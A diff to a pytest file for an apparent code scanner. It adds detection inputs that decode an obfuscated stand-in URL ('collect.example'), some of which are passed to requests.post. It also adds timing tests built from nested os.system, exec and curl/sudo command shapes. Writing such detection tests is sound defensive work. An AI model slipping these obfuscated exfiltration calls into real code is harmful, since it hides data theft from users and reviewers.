@@ -1,6 +1,8 @@
 import base64
 import codecs
+import time
 import zlib
+from collections.abc import Callable
 
 import pytest
 
@@ -440,6 +442,7 @@ HIDDEN = "http://collect.example/x"
             )
         ),
         f"base64.b64decode(b'{encoded(HIDDEN)}').decode()",
+        f"base64.b64decode(s='{encoded(HIDDEN)}', validate=True)",
         f"base64.urlsafe_b64decode('{encoded(HIDDEN)}')",
         f"base64.b32decode('{base64.b32encode(HIDDEN.encode()).decode()}')",
         f"requests.post(bytes.fromhex('{HIDDEN.encode().hex()}').decode())",
@@ -556,3 +559,66 @@ def test_a_path_outside_the_folder_is_a_note(call: str) -> None:
 )
 def test_other_files_are_not_noted(call: str) -> None:
     assert scan(call) == []
+
+
+# Hostile files must not stall the scan
+
+EVERY_MEANING = "".join(
+    f"from {module} import {name} as s\n"
+    for module, names in {
+        "os": "system popen",
+        "subprocess": "run getoutput",
+        "builtins": "exec compile",
+        "requests": "get post",
+        "base64": "b64decode b32decode b85decode a85decode",
+        "binascii": "unhexlify",
+        "codecs": "decode",
+        "zlib": "decompress",
+        "shlex": "quote",
+    }.items()
+    for name in names.split()
+)
+# Each shape makes a file of about n characters.
+SHAPES: dict[str, Callable[[int], str]] = {
+    "nested calls": lambda n: "import os\n" + f"{'os.system(' * 90}x{')' * 90}\n" * (n // 1000),
+    "nested aliases": lambda n: EVERY_MEANING + f"{'s(' * 90}x{')' * 90}\n" * (n // 270),
+    "aliases": lambda n: EVERY_MEANING + "s('aaaaaaaa')\n" * (n // 14),
+    "many aliases": lambda n: "".join(
+        f"from os import system as a{i}\na{i}(1)\n" for i in range(n // 40)
+    ),
+    "star imports": lambda n: "".join(f"from m{i} import *\n" for i in range(n // 20)),
+    "long command": lambda n: f"import os\nos.system('{'curl a ' * (n // 7)}')",
+    "long pipe": lambda n: f"import os\nos.system('{'curl a|' * (n // 7)}')",
+    "long options": lambda n: f"import os\nos.system('curl a|sudo{' -a' * (n // 3)}!')",
+    "additions": lambda n: "import os\n" + f"os.system({'1+' * 900}1)\n" * (n // 1800),
+    "parameters": lambda n: (
+        f"import os\n@tool\ndef f({','.join(f'a{i}' for i in range(n // 60))}):\n"
+        + "".join(f" def g{i}(b): os.system(a{i})\n" for i in range(n // 60))
+    ),
+    "one line": lambda n: f"@tool\ndef f(a): {'exec(a);' * (n // 8)}",
+    "f-string": lambda n: f"exec(f'{'{x}' * (n // 3)}')",
+}
+
+
+def seconds(source: str) -> float:
+    def once() -> float:
+        start = time.process_time()
+        scan(source)
+        return time.process_time() - start
+
+    return min(once() for _ in range(3))
+
+
+@pytest.mark.parametrize("shape", SHAPES)
+def test_the_time_grows_with_the_size_and_not_faster(shape: str) -> None:
+    make = SHAPES[shape]
+    small, large = seconds(make(25_000)), seconds(make(100_000))
+    assert large < 3
+    # Four times the size: about 4 times as long, where a quadratic rule takes 16 times.
+    assert large < 9 * small + 0.05
+
+
+def test_an_f_string_that_would_stall_the_parser_is_not_parsed() -> None:
+    (finding,) = scan(f"x = f'{'{x}' * 600_000}'")
+    assert finding.severity == "medium" and "not fully checked" in finding.message
+    assert scan(f"x = [{'{1},' * 200_000}]\ny = 'pdf'") == []  # no f-string, so it is parsed
